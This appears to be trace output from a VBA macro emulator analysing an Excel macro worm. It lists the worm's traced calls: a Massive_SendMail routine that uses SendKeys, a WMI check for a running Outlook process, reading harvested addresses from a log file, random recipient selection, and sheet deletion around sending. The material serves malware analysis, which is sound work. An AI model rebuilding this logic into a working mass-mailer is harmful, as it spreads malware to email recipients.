+PCODE:ToDOLE:Massive_SendMail:576                , HostAction        , SendKeys("%s", Wait: true)
+PCODE:ToDOLE:Massive_SendMail:577                , HostAction        , DoEvents()
+PCODE:ToDOLE:if_outlook_open:585                 , HostAction        , GetObject("WinMgmts:").InstancesOf("Win32_Process")
+PCODE:ToDOLE:if_outlook_open:585                 , HostAction        , GetObject("WinMgmts:")
+PCODE:ToDOLE:RadomNine:600                       , FullEvaluation    , i -> 1
+PCODE:ToDOLE:RadomNine:606                       , HostAction        , Randomize()
+PCODE:ToDOLE:get_ten_address:616                 , PartialEvaluation , Split(ReadOut("D:\\Collected_Address\\log.txt"), vbCrLf)
+PCODE:ToDOLE:get_ten_address:616                 , CallEvaluation    , ReadOut("D:\\Collected_Address\\log.txt")
+PCODE:ToDOLE:get_ten_address:617                 , PartialEvaluation , Split(RadomNine(((UBound(singleAddress_arr) - LBound(singleAddress_arr)) + 1)), "$$")
+PCODE:ToDOLE:get_ten_address:617                 , CallEvaluation    , RadomNine(((UBound(singleAddress_arr) - LBound(singleAddress_arr)) + 1))
+PCODE:ToDOLE:get_ten_address:618                 , FullEvaluation    , i -> 1
+PCODE:ToDOLE:get_ten_address:619                 , PartialEvaluation , singleAddress_arr((CInt(krr(1)) - 1))
+PCODE:ToDOLE:get_ten_address:619                 , PartialEvaluation , krr(1)
+PCODE:ToDOLE:ReadOut:626                         , FullEvaluation    , Fso -> CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+PCODE:ToDOLE:ReadOut:627                         , FullEvaluation    , FileText[Scripting.TextStream] -> Fso[scRiPTinG.fiLEsysTeMoBjEcT].OpenTextFile(FullPath, 1, false, -1)
+PCODE:ToDOLE:ReadOut:629                         , HostAction        , FileText[Scripting.TextStream].Close
+PCODE:ToDOLE:CreateFile:635                      , FullEvaluation    , Fso -> CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+PCODE:ToDOLE:CreateFile:636                      , HostAction        , Fso[scRiPTinG.fiLEsysTeMoBjEcT].CreateFolder(Left(pathf, ((len pathf) - 10)))
+PCODE:ToDOLE:CreateFile:638                      , FullEvaluation    , FileText[Scripting.TextStream] -> Fso[scRiPTinG.fiLEsysTeMoBjEcT].OpenTextFile(pathf, 2, false, -1)
+PCODE:ToDOLE:CreateFile:639                      , HostAction        , FileText[Scripting.TextStream].Write(FragMark)
+PCODE:ToDOLE:CreateFile:640                      , HostAction        , FileText[Scripting.TextStream].Close
+PCODE:ToDOLE:CreateFile:642                      , FullEvaluation    , FileText[Scripting.TextStream] -> Fso[scRiPTinG.fiLEsysTeMoBjEcT].OpenTextFile(pathf, 2, true, -1)
+PCODE:ToDOLE:CreateFile:643                      , HostAction        , FileText[Scripting.TextStream].Write(FragMark)
+PCODE:ToDOLE:CreateFile:644                      , HostAction        , FileText[Scripting.TextStream].Close
+PCODE:ToDOLE:RestoreBeforeSend:657               , PartialEvaluation , aa.Delete
+PCODE:ToDOLE:RestoreBeforeSend:662               , PartialEvaluation , sht.Delete
+PCODE:ToDOLE:RestoreBeforeSend:665               , HostAction        , Sheets(1).Select
+PCODE:ToDOLE:RestoreBeforeSend:666               , HostAction        , Sheets.Add
+PCODE:ToDOLE:RestoreAfterOpen:697                , HostAction        , Sheets(del_sht).Delete
